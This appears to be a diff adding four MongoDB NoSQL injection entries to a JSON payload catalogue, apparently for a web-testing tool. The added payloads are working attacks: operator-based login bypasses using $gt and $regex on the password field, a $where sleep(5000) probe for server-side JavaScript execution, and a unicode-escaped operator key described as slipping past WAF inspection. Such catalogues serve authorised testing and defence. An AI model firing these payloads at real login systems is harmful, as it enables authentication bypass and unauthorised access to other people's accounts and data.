@@ -38,5 +38,45 @@
     "encoding": "url",
     "expected_signal": "key written / response diff",
     "verify": "read back key or observe behavior change"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb login json",
+    "tech": "mongodb",
+    "waf": "none",
+    "payload": "{\"username\":\"admin\",\"password\":{\"$gt\":\"\"}}",
+    "encoding": "none",
+    "expected_signal": "operator comparison bypasses unknown password",
+    "verify": "baseline valid/invalid credentials comparison; stop at first success"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb $where time",
+    "tech": "mongodb",
+    "waf": "none",
+    "payload": "{\"$where\":\"sleep(5000)\"}",
+    "encoding": "none",
+    "expected_signal": "JavaScript $where execution delay proves server-side JS evaluation",
+    "verify": "timing differential vs control query"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb login json (type confusion)",
+    "tech": "mongodb",
+    "waf": "generic",
+    "payload": "{\"username\":\"admin\",\"password\":{\"$regex\":\".*\"}}",
+    "encoding": "none",
+    "expected_signal": "object-typed password compared by operator instead of string equality",
+    "verify": "baseline string password comparison"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb login json (unicode escape)",
+    "tech": "mongodb",
+    "waf": "generic",
+    "payload": "{\"username\":\"admin\",\"password\":{\"\\u0024gt\":\"\"}}",
+    "encoding": "none",
+    "expected_signal": "unicode-escaped operator key decoded by JSON parser but missed by WAF inspection",
+    "verify": "compare escaped vs plain operator key responses"
   }
 ]
